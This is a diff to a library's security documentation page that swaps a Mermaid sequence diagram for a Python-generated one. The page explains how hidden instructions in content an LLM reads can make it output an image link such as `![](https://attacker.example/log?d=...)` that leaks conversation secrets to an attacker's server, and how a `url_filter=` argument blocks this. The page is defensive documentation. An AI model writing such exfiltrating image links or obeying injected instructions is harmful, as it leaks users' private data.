@@ -2,6 +2,10 @@
 title: "Security Considerations"
 guide-section: "Advanced Usage"
 tags: [Security, HTML]
+include-in-header:
+  - text: |
+      <link rel="stylesheet" href="../assets/diagrams/diagrams.css">
+      <script src="../assets/diagrams/diagrams.js" defer></script>
 ---
 
 Markdown from users and LLMs can hold raw HTML, `javascript:` links, and images that load from
@@ -67,22 +71,16 @@ an LLM chat. Instructions hidden in a web page or document that the model reads 
 write an image like `![](https://attacker.example/log?d=...)`, with private details from the
 conversation in the URL. The attacker's server receives them the moment the reply is shown:
 
-```{mermaid}
-%%{init: {"sequence": {"width": 120, "actorMargin": 40, "mirrorActors": false}}}%%
-sequenceDiagram
-    participant Model
-    participant App
-    participant Browser
-    participant Attacker as attacker.example
-    Note over Model: Reads hidden<br/>instructions
-    Model->>App: An image whose URL<br/>holds a secret
-    alt without url_filter=
-        App->>Browser: HTML with the image
-        Browser->>Attacker: GET /log?d=secret
-    else with url_filter=
-        App->>Browser: HTML without it
-        Note over Browser,Attacker: Nothing is fetched
-    end
+```{python}
+#| echo: false
+from _diagrams import leak
+
+leak(
+    alt="The model reads hidden instructions, and gives the app an image whose URL holds a "
+    "secret: ![](…/log?d=secret). Without url_filter=, the app gives the browser HTML with the "
+    "image, and the browser sends GET /log?d=secret to attacker.example. With url_filter=, the "
+    "app gives the browser HTML without the image, and nothing is fetched."
+)
 ```
 
 The `url_filter=` argument decides where each link and image may point. It's a function that's
